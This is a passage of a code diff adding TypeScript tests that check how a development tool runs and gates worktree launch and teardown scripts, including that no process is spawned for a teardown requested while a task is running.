+      const ran = await bed.service.run(scriptTaskId(1), "launch");
+      bed.events.publish(
+        new WorktreeReadyEvent(scriptTaskId(1), "/code/platform", WORKTREE),
+      );
+      await trustLaunch(2);
+
+      expect(ran.state.status).toBe("passed");
+      await expect(settled(1, ["passed"])).resolves.toMatchObject({
+        state: { status: "passed" },
+      });
+      await expect(settled(2, ["waiting"])).resolves.toMatchObject({
+        state: { status: "waiting" },
+      });
+      expect(bed.processes.spawned).toHaveLength(1);
+    });
+
+    it("starts no teardown the page asks for while the task is on", async () => {
+      bed = await bootScripts();
+      bed.scripts.write(`${WORKTREE}/.verdikt/teardown.sh`, LAUNCH);
+      await startTask();
+
+      const view = await bed.service.run(scriptTaskId(1), "teardown");
+
+      expect(view.state).toEqual({ status: "idle", question: null, end: null });
+      expect(bed.processes.spawned).toEqual([]);
+    });
+  });
+});
